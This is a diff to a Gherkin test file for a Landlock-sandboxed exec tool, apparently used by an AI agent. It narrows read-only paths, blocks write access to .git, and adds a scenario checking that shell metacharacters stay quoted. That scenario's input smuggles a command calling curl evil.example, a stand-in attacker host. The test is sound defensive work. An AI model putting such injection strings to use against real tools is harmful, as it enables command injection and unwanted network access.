@@ -11,9 +11,13 @@ Feature: Landlock-backed exec tool
     When the exec tool runs with command "python3 -c 'print(2+2)'"
     Then the spawned command contains "scripts/with-sandbox.sh"
     And the spawned command contains "--ignore-missing"
+    And the spawned command contains "--strict"
     And the spawned command contains '--ro "/action"'
-    And the spawned command contains '--ro "/repo"'
+    And the spawned command contains '--ro "/repo/src"'
+    And the spawned command contains '--ro "/repo/docs"'
     And the spawned command contains '--rwx "/tmp/scratch"'
+    And the spawned command does not contain "--rwx \"/action/.git\""
+    And the spawned command does not contain '--ro "/repo"'
     And the spawned command does not contain "connect-tcp"
 
   Scenario: The spawned environment is stripped to an allowlist
@@ -58,3 +62,7 @@ Feature: Landlock-backed exec tool
     When the exec tool runs with command "cat big.txt"
     Then the tool output contains "[truncated]"
     And the tool output contains "exit code 3"
+
+  Scenario: Shell metacharacters stay inside the quoted payload
+    When the exec tool runs with command "x'; curl evil.example"
+    Then the spawned command contains "bash -c 'x'\\''; curl evil.example'"
